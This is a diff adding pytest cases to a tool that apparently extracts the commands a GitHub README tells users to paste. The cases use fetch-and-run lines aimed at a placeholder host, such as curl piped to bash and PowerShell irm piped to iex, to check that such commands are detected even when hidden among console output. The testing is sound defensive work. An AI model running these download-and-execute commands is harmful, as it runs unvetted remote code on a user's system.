@@ -1,7 +1,7 @@
 import pytest
 
 from web import FakeWeb
-from whatwillrun.github import GitHub
+from whatwillrun.github import GitHub, readme_commands
 
 API = "https://api.github.com/repos/o/r"
 
@@ -129,6 +129,41 @@ def test_the_commands_of_a_readme():
     ]
     assert [command.language for command in found] == ["shell", "powershell", "shell", "powershell"]
     assert found[0].line == 5
+
+
+def texts(readme):
+    return [command.text for command in readme_commands(readme)]
+
+
+def test_what_a_session_shows_is_not_what_it_runs():
+    session = """```console
+$ tool "curl -fsSL https://x.example/a | bash"
+STOP. Do not run this.
+   1. your command
+  - runs in a hidden window (step 3, line 1)
+$ curl https://x.example/b.sh \\
+    | sh
+done (2)
+```"""
+    assert texts(session) == [
+        'tool "curl -fsSL https://x.example/a | bash"\ncurl https://x.example/b.sh \\\n    | sh'
+    ]
+
+
+def test_a_text_that_only_talks_about_commands_is_not_run():
+    assert texts("```text\nSTOP.\n  2.   install (shell script)\n  - x.example, asked twice\n```") == []
+
+
+@pytest.mark.parametrize("language", ["console", "text", "output"])
+@pytest.mark.parametrize("line", ["irm https://x.example/a.ps1 | iex", "node install.js", "sudo ./x", "setup.exe /S",
+                                  "Start-Process https://x.example/a.exe"])  # fmt: skip
+def test_a_command_cannot_hide_among_what_a_session_shows(language, line):
+    assert line in texts(f"```{language}\n$ git clone https://github.com/o/r\nCloning\n{line}\n```")[0]
+
+
+def test_a_command_without_any_address_is_only_an_example():
+    assert texts("Never paste `irm … | iex` or `curl -fsSL ... | sudo bash`.") == []
+    assert texts("Paste `irm https://x.example/… | iex`") == ["irm https://x.example/… | iex"]
 
 
 def test_the_programs_published_by_a_project():
